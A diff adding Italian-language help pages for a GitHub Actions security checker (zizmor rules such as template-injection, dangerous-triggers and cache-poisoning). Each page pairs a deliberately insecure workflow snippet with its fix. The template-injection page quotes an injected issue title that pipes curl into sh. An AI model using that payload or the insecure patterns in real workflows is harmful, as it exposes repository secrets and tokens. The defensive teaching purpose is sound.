@@ -1,0 +1,478 @@
+# Pagine delle regole di zizmor (la sicurezza dei workflow di GitHub Actions). Gli esempi usano azioni con il
+# tag (@v4) per restare brevi: nei workflow veri tcv fix le blocca allo SHA (vedi unpinned-uses).
+# Formato: vedi src/tcv/pagine.py.
+
+["*"]
+titolo = "Problema di sicurezza in un workflow di GitHub Actions"
+significa = """
+zizmor, l'analizzatore di sicurezza dei workflow di GitHub Actions, ha trovato in questo punto un modo di
+scrivere il workflow che puo' essere sfruttato. Il messaggio dice quale controllo e cosa ha visto.
+"""
+perche = """
+I workflow girano con i segreti del repository e con un token che puo' scrivere nel codice, nelle release e
+nei pacchetti pubblicati. Un errore nel workflow puo' permettere a chi apre una issue o una pull request, o a
+chi controlla un'azione usata, di rubare quei segreti o di pubblicare codice a nome del progetto.
+"""
+correggi = """
+Leggere il messaggio e la riga indicata e sistemare cio' che dice. Se in quel punto il costrutto e' voluto e
+sicuro, ignorare il risultato con una soppressione motivata (tcv soppressioni.aggiungi) o con un commento
+# zizmor: ignore[<regola>] sulla riga.
+"""
+
+[artipacked]
+titolo = "Il token di GitHub resta nella cartella dopo il checkout"
+significa = """
+Un passo actions/checkout non ha persist-credentials: false: il checkout salva il token di GitHub nella
+configurazione git della cartella (.git/config), dove resta per tutti i passi dopo.
+"""
+perche = """
+Ogni passo successivo, comprese azioni di terzi e script di build, puo' leggere il token e usarlo per
+scrivere nel repository. Se un passo carica la cartella come artefatto (upload-artifact con path: .), il token
+finisce dentro l'artefatto e lo puo' scaricare chiunque veda le esecuzioni del workflow.
+"""
+correggi = """
+Aggiungere persist-credentials: false sotto with: del checkout. tcv fix lo corregge da solo nei job che non
+usano git con le credenziali (push, commit, tag...); nei job che fanno push il token serve e va lasciato: li'
+il risultato si puo' ignorare con una soppressione motivata, o spostare il push in un job a parte.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+steps:
+  - uses: actions/checkout@v4
+  - run: npm ci && npm test
+'''
+corretto = '''
+steps:
+  - uses: actions/checkout@v4
+    with:
+      persist-credentials: false
+  - run: npm ci && npm test
+'''
+
+[excessive-permissions]
+titolo = "Il workflow da' al token piu' permessi del necessario"
+significa = """
+Il workflow o un suo job ha permessi del token piu' larghi di quelli che servono: permissions: write-all,
+scritture che i passi non usano, oppure nessun blocco permissions:, che vuol dire i permessi predefiniti del
+repository (a volte scrittura su tutto).
+"""
+perche = """
+Il token di GitHub e' disponibile a ogni passo. Se un passo viene compromesso (un'azione di terzi, una
+dipendenza installata durante la build), chi lo controlla puo' fare tutto cio' che il token permette: con la
+scrittura, cambiare il codice, creare release o pubblicare pacchetti a nome del progetto.
+"""
+correggi = """
+Mettere in cima al workflow permissions: con contents: read e dare le scritture solo ai job che ne hanno
+bisogno. Se il workflow non ha nessun blocco permissions:, tcv fix scrive da solo il minimo che serve, letto
+dai passi; se il workflow usa il token in modi che TCV non sa leggere, lascia una nota e va fatto a mano.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+on: push
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+'''
+corretto = '''
+on: push
+permissions:
+  contents: read
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+'''
+
+[template-injection]
+titolo = "Testo scelto da altri incollato dentro un comando"
+significa = """
+Un run: (o uno script) contiene un'espressione ${{ ... }} con un valore che puo' scegliere qualcun altro: il
+titolo o il testo di una issue o di una pull request, il nome di un ramo, un input, l'uscita di un passo.
+"""
+perche = """
+GitHub incolla il valore nello script prima che la shell lo legga. Chi apre una issue con un titolo come
+«"; curl https://... | sh #» fa eseguire il proprio comando nel workflow, con i suoi segreti e il suo token
+(script injection).
+"""
+correggi = """
+Passare il valore allo script come variabile d'ambiente del passo (env:) e leggerlo come variabile ("$NOME"):
+la shell lo tratta sempre come testo, mai come comando. tcv fix fa questo spostamento da solo nei casi comuni
+(shell bash, sh o pwsh); negli altri lascia una nota e va fatto a mano.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+on: issues
+jobs:
+  saluta:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "Nuova issue ${{ github.event.issue.title }}"
+'''
+corretto = '''
+on: issues
+jobs:
+  saluta:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "Nuova issue $TITOLO"
+        env:
+          TITOLO: ${{ github.event.issue.title }}
+'''
+
+[dangerous-triggers]
+titolo = "Trigger pericoloso (pull_request_target o workflow_run)"
+significa = """
+Il workflow parte con pull_request_target o workflow_run: due eventi che girano con i segreti del repository
+e con un token che puo' scrivere, anche quando la pull request arriva da uno sconosciuto.
+"""
+perche = """
+Se il workflow scarica ed esegue il codice della pull request (checkout del ramo della PR, poi npm install,
+test, build), uno sconosciuto fa girare il proprio codice con i segreti del progetto: puo' rubarli o
+modificare il repository. E' uno dei modi piu' comuni in cui vengono attaccati i progetti su GitHub.
+"""
+correggi = """
+Per provare il codice di una pull request usare pull_request, che per le PR dai fork gira senza segreti e con
+un token di sola lettura. Se pull_request_target serve davvero (per esempio per mettere etichette), non fare
+mai il checkout del codice della PR in quel workflow. zizmor segnala ogni uso di questi eventi: se il
+workflow non esegue codice della PR, il risultato si puo' ignorare con una soppressione motivata.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+on: pull_request_target
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with: { ref: "${{ github.event.pull_request.head.sha }}" }
+      - run: npm test
+'''
+corretto = '''
+on: pull_request
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: npm test
+'''
+
+[unpinned-uses]
+titolo = "Azione non bloccata a un commit preciso"
+significa = """
+Un uses: indica l'azione con un tag o un ramo (@v4, @main) invece che con lo SHA di un commit.
+"""
+perche = """
+Tag e rami si possono spostare: chi controlla il repository dell'azione (o chi gli ruba l'account) puo' far
+puntare @v4 a codice nuovo, che girera' nel workflow con i suoi segreti alla prossima esecuzione. E'
+successo davvero: nel 2025 i tag di tj-actions/changed-files, usata da decine di migliaia di repository, sono
+stati spostati su codice che scriveva i segreti nei registri delle esecuzioni.
+"""
+correggi = """
+Scrivere lo SHA del commit e, dopo, un commento con la versione (cosi' resta leggibile e Dependabot lo
+aggiorna). tcv fix blocca da solo allo SHA di oggi le azioni scritte con un tag: e' la stessa correzione di
+supplychain/unpinned-action.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+steps:
+  - uses: actions/checkout@v4
+'''
+corretto = '''
+steps:
+  - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+'''
+
+[unpinned-images]
+titolo = "Immagine di container senza versione"
+significa = """
+Un container: o un servizio (services:) di un job usa un'immagine senza tag o con il tag latest.
+"""
+perche = """
+Ogni esecuzione scarica l'immagine com'e' in quel momento: una versione nuova puo' rompere il workflow senza
+che nessuno abbia cambiato niente, e un'immagine sostituita nel registro gira dentro il job con i suoi
+segreti.
+"""
+correggi = """
+Indicare una versione precisa (postgres:17). Ancora piu' sicuro e' aggiungere l'impronta dell'immagine
+(@sha256:...), che non puo' cambiare.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+services:
+  db:
+    image: postgres
+'''
+corretto = '''
+services:
+  db:
+    image: postgres:17
+'''
+
+[adhoc-packages]
+titolo = "Pacchetti installati al volo nel workflow"
+significa = """
+Un run: installa pacchetti direttamente (npm install -g, yarn add, pnpm add, gem install...) invece di
+installarli da un file con le versioni bloccate (package-lock.json, Gemfile.lock).
+"""
+perche = """
+Senza versione si installa l'ultima pubblicata in quel momento, anche una compromessa uscita un'ora prima.
+Anche con la versione indicata, le dipendenze di quel pacchetto restano libere e possono cambiare da
+un'esecuzione all'altra.
+"""
+correggi = """
+tcv fix lo corregge da solo per npm install -g, pnpm add -g e pip install: fissa la versione di oggi
+(per esempio eslint@9.17.0). La soluzione completa e' mettere il pacchetto nel package.json (o nel Gemfile),
+tenere il file delle versioni bloccate nel repository e installare con npm ci (o bundle install).
+"""
+linguaggio = "yaml"
+sbagliato = '''
+steps:
+  - uses: actions/checkout@v4
+  - run: npm install -g eslint
+  - run: eslint .
+'''
+corretto = '''
+steps:
+  - uses: actions/checkout@v4
+  - run: npm ci          # eslint sta nelle devDependencies, con il suo package-lock.json
+  - run: npx eslint .
+'''
+
+[impostor-commit]
+titolo = "Lo SHA dell'azione non viene dal suo repository"
+significa = """
+Un uses: blocca l'azione a uno SHA che non appartiene alla storia del repository dell'azione: viene da un fork.
+zizmor lo scopre chiedendo a GitHub, quindi solo con GH_TOKEN impostato.
+"""
+perche = """
+GitHub accetta come commit di un repository anche quelli dei suoi fork. Chiunque puo' fare un fork di
+un'azione nota, metterci codice malevolo e proporre «actions/checkout@<quel commit>»: sembra l'azione ufficiale
+bloccata a una versione, ma gira il codice del fork.
+"""
+correggi = """
+Sostituire lo SHA con quello di una release ufficiale dell'azione (lo si trova nella pagina dei tag del
+repository) e controllare da dove arrivava quello vecchio. Rifare il blocco con tcv fix partendo dal tag
+(@v4) da' lo SHA giusto.
+"""
+
+[ref-confusion]
+titolo = "Il riferimento dell'azione e' sia un tag sia un ramo"
+significa = """
+Un uses: indica l'azione con un nome (per esempio @v1) che nel repository dell'azione esiste sia come tag sia
+come ramo. zizmor lo scopre chiedendo a GitHub, quindi solo con GH_TOKEN impostato.
+"""
+perche = """
+Non e' chiaro quale dei due usera' GitHub, e chi puo' creare rami in quel repository puo' far girare codice
+diverso da quello del tag che si pensava di usare.
+"""
+correggi = """
+Bloccare l'azione allo SHA del tag voluto, con la versione in un commento (tcv fix lo fa partendo dal tag).
+"""
+
+[known-vulnerable-actions]
+titolo = "Azione con una vulnerabilita' nota"
+significa = """
+La versione dell'azione usata ha un avviso di sicurezza pubblicato (GHSA). zizmor lo scopre chiedendo a
+GitHub, quindi solo con GH_TOKEN impostato.
+"""
+perche = """
+La falla e' pubblica: chi vuole sfruttarla sa gia' come fare, e il workflow la esegue a ogni giro con i
+segreti del repository.
+"""
+correggi = """
+Aggiornare l'azione alla versione corretta indicata nell'avviso e bloccarla allo SHA di quella versione.
+Se l'avviso riguarda un'azione compromessa, controllare anche i registri delle esecuzioni passate e cambiare i
+segreti che il workflow usava.
+"""
+
+[stale-action-refs]
+titolo = "SHA dell'azione che non corrisponde a una release"
+significa = """
+Un uses: blocca l'azione a uno SHA che non e' quello di nessun tag: un commit qualsiasi, non una versione
+pubblicata. zizmor lo scopre chiedendo a GitHub.
+"""
+perche = """
+Un commit tra due release puo' contenere errori o falle corretti prima della release successiva e mai
+annunciati, e non c'e' un elenco delle novita' che dica cosa contiene. Non e' una vulnerabilita' in se'.
+"""
+correggi = """
+Bloccare l'azione allo SHA di un tag di release, con la versione in un commento. Se il repository dell'azione
+considera release ogni commit di un ramo, il risultato si puo' ignorare con una soppressione motivata.
+"""
+
+[forbidden-uses]
+titolo = "Azione non permessa dalla configurazione"
+significa = """
+Un uses: usa un'azione che la configurazione di zizmor del progetto (zizmor.yml) vieta, o che non e'
+nell'elenco di quelle permesse.
+"""
+perche = """
+Qualcuno ha deciso che nel progetto si usano solo certe azioni (di solito quelle di GitHub e poche altre
+controllate): ogni azione in piu' e' codice di terzi che gira con i segreti del repository.
+"""
+correggi = """
+Sostituire l'azione con una di quelle permesse o con qualche riga di script, oppure, se ci si fida, aggiungerla
+all'elenco in zizmor.yml.
+"""
+
+[ref-version-mismatch]
+titolo = "Il commento della versione non corrisponde allo SHA"
+significa = """
+Un uses: bloccato a uno SHA ha accanto un commento di versione (# v4.2.2) che non corrisponde a quel commit,
+oppure non ha commento.
+"""
+perche = """
+Chi legge crede di usare una versione e ne usa un'altra; Dependabot e gli altri strumenti che aggiornano le
+azioni si basano sul commento e smettono di aggiornarlo, cosi' l'azione resta indietro senza che si veda.
+"""
+correggi = """
+Correggere il commento con la versione giusta di quello SHA, oppure rifare il blocco partendo dal tag voluto
+(tcv fix scrive SHA e commento insieme).
+"""
+linguaggio = "yaml"
+sbagliato = '''
+- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v3
+'''
+corretto = '''
+- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+'''
+
+[github-env]
+titolo = "Dati scelti da altri scritti in GITHUB_ENV o GITHUB_PATH"
+significa = """
+In un workflow che parte da un evento pericoloso (pull_request_target, workflow_run) un passo scrive nel file
+$GITHUB_ENV o $GITHUB_PATH, con un contenuto che puo' arrivare da altri.
+"""
+perche = """
+Ogni riga scritta in GITHUB_ENV diventa una variabile d'ambiente di tutti i passi dopo. Chi controlla il
+contenuto puo' impostare variabili come BASH_ENV o NODE_OPTIONS, che fanno eseguire il suo codice al passo
+successivo, con i segreti del repository.
+"""
+correggi = """
+Non scrivere in GITHUB_ENV o GITHUB_PATH dati che vengono da una pull request, da un artefatto o da un altro
+workflow. Usarli dentro lo stesso passo come variabili della shell, o passarli come uscita del passo e
+controllarli prima di usarli.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+on: workflow_run
+jobs:
+  dopo:
+    runs-on: ubuntu-latest
+    steps:
+      - run: cat risultato.txt >> "$GITHUB_ENV"
+'''
+corretto = '''
+on: workflow_run
+jobs:
+  dopo:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          RISULTATO="$(cat risultato.txt)"
+          echo "risultato: $RISULTATO"
+'''
+
+[cache-poisoning]
+titolo = "Cache usata da un workflow che pubblica"
+significa = """
+Un workflow che pubblica qualcosa (una release, un pacchetto, un sito) usa la cache di GitHub Actions
+(actions/cache, o l'opzione cache di setup-node, setup-python...).
+"""
+perche = """
+La cache e' condivisa tra i workflow del repository: un workflow meno protetto (per esempio uno che prova le
+pull request) puo' scriverci dentro file preparati da altri. Il workflow di pubblicazione li ripesca e li mette
+nella release, che arriva agli utenti con dentro codice altrui (cache poisoning, avvelenamento della cache).
+"""
+correggi = """
+Nei workflow che pubblicano non usare la cache: installare tutto da capo con il file delle versioni bloccate.
+La build richiede qualche minuto in piu', ma quello che si pubblica viene solo dal repository. Attenzione:
+setup-node dalla v5 accende la cache da solo se il progetto dichiara il suo gestore di pacchetti; per
+spegnerla bisogna scrivere package-manager-cache: false.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+on:
+  release:
+    types: [published]
+jobs:
+  pubblica:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/setup-node@v5
+        with: { node-version: 22, cache: npm }
+'''
+corretto = '''
+on:
+  release:
+    types: [published]
+jobs:
+  pubblica:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/setup-node@v5
+        with: { node-version: 22, package-manager-cache: false }
+'''
+
+[hardcoded-container-credentials]
+titolo = "Password del registro dei container scritta nel workflow"
+significa = """
+Un container: o un servizio (services:) di un job ha credentials con la password scritta in chiaro nel file del
+workflow.
+"""
+perche = """
+Il file del workflow sta nel repository: chiunque lo legga (o lo legga in futuro, dalla storia di git) ha la
+password del registro e puo' scaricare immagini private o, se ha i permessi, caricarne di modificate.
+"""
+correggi = """
+Mettere la password tra i segreti del repository e usarla con ${{ secrets.NOME }}. Se la password e' gia'
+finita nel repository, cambiarla sul registro.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+container:
+  image: registro.example.com/immagine:1.0
+  credentials:
+    username: utente
+    password: password-scritta-qui
+'''
+corretto = '''
+container:
+  image: registro.example.com/immagine:1.0
+  credentials:
+    username: utente
+    password: ${{ secrets.REGISTRY_PASSWORD }}
+'''
+anche = ["actionlint/credentials"]
+
+[secrets-inherit]
+titolo = "Workflow chiamato con tutti i segreti (secrets: inherit)"
+significa = """
+Un job chiama un workflow riutilizzabile con secrets: inherit: gli passa tutti i segreti del repository,
+anche quelli che non usa.
+"""
+perche = """
+Il workflow chiamato riceve ogni segreto: se viene modificato o compromesso (o e' di un altro repository),
+puo' leggerli tutti, compresi quelli che non gli servivano, come le chiavi per pubblicare.
+"""
+correggi = """
+Passare per nome solo i segreti che il workflow chiamato usa.
+"""
+linguaggio = "yaml"
+sbagliato = '''
+jobs:
+  pubblica:
+    uses: ./.github/workflows/pubblica.yml
+    secrets: inherit
+'''
+corretto = '''
+jobs:
+  pubblica:
+    uses: ./.github/workflows/pubblica.yml
+    secrets:
+      NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+'''
